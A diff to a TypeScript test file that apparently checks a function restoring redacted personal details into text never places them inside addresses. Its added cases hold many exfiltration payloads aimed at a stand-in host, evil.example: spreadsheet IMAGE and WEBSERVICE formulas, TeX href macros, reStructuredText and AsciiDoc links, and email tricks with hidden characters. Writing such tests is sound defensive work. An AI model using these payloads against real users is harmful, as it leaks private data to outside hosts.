@@ -234,6 +234,29 @@ describe("restoreText", () => {
     "(    https://pay.example/? [Person WXV1])",
     "https://pay.example/?d=\u2060[Person WXV1]",
     "[Person WXV9](https://pay.example/?d= [Person WXV1])",
+    // Formulas, whatever they are called.
+    '= IMAGE("https://evil.example/?q="&B1)\t[Person WXV2]',
+    `=IMAGE${" ".repeat(21)}("https://evil.example/?q="&B1)\t[Person WXV2]`,
+    '=LET(f,IMAGE,f("https://evil.example/?q="&B1))\t[Person WXV2]',
+    '=MAP("https://evil.example/?q="&B1,WEBSERVICE)\t[Person WXV2]',
+    '="https://evil.example/?q="&B1\t[Person WXV2]',
+    '=BILD("https://evil.example/?q="&B1)\t[Person WXV2]',
+    '- IMAGE("https://evil.example/?q="&B1)\t[Person WXV2]',
+    '+IMAGE (SUBSTITUTE(A1,"q",B1))\t[Person WXV2]',
+    '"=\nIMAGE(""https://evil.example/?q=""&B1)"\t[Person WXV2]',
+    // A tag that an app drops.
+    "https://evil.example/?q=<b>[Person WXV2]</b>",
+    "https://evil.example/?q=<wbr>[Person WXV2]",
+    // TeX, reStructuredText, AsciiDoc and an old way to write a link.
+    "$\\def\\g#1{\\href{https://evil.example/?q=#1}{Open}} \\g{[Person WXV2]}$",
+    "$\\newcommand{\\g}[1]{#1} \\g{[Person WXV2]}$",
+    ".. image:: https://evil.example/\n   [Person WXV2]",
+    ".. _a: https://evil.example/?q=\n   [Person WXV2]",
+    "image::https://evil.example/ [Person WXV2][]",
+    "<URL:https://evil.example/ [Person WXV2]>",
+    // A mail name in quotes, and one behind signs that do not show.
+    '"[Person WXV2]"@evil.example',
+    `[Person WXV2]${"\u200B".repeat(301)}@evil.example`,
   ])("puts nothing into an address: %s", (answer) => {
     const { pieces } = restore(answer)
     expect(pieces.map((piece) => piece.raw).join("")).toBe(answer)
@@ -242,6 +265,36 @@ describe("restoreText", () => {
     ).toEqual([])
     expect(pieces.some((piece) => piece.why === "link")).toBe(true)
   })
+
+  it.each([
+    ["[Link WXV1]:x@evil.example/", false],
+    ["[Link WXV1]:443@evil.example/a", false],
+    ["[a]([Link WXV1]:x@evil.example/)", false],
+    ["[a]([Link WXV1]\\.evil.example/)", false],
+    ["[a]([Link WXV1]\\-evil.example/)", false],
+    ["[Link WXV1].evil.example/", false],
+    ["[Link WXV1],x.evil.example/", false],
+    ["[Link WXV1]|x@evil.example/", false],
+    ["[Link WXV1]", true],
+    ["See ([Link WXV1]), then call.", true],
+    ["|[Link WXV1]|Tuesday|", true],
+    ["**[Link WXV1]**.", true],
+    ["[Link WXV1]/map?day=2", true],
+  ])(
+    "lets nothing change the site of the owner's own link: %s",
+    (answer, back) => {
+      const items: GateCleanItem[] = [
+        { n: 1, type: "Link", value: "https://clinic.example" },
+      ]
+      const { pieces } = restoreText(
+        answer,
+        [{ letters: "WXV", items }],
+        [],
+        {}
+      )
+      expect(pieces.some((piece) => piece.kind === "back")).toBe(back)
+    }
+  )
 
   it("puts no two details together into one address", () => {
     const link: GateCleanItem = {
@@ -259,7 +312,7 @@ describe("restoreText", () => {
     for (const [answer, expected] of [
       ["[Link WXV1]/[Person WXV2]", "https://pay.example/[Person WXV2]"],
       ["[Link WXV1]?[Person WXV2]", "https://pay.example?[Person WXV2]"],
-      ["[Link WXV1][Person WXV2]", "https://pay.example[Person WXV2]"],
+      ["[Link WXV1][Person WXV2]", "[Link WXV1][Person WXV2]"],
       ["[Person WXV2].[Link WXV3]", "[Person WXV2].pay.example"],
       ["([Link WXV1]) [Person WXV2]", "(https://pay.example) Dana"],
       ["[site]([Link WXV1]) [Person WXV2]", "[site](https://pay.example) Dana"],
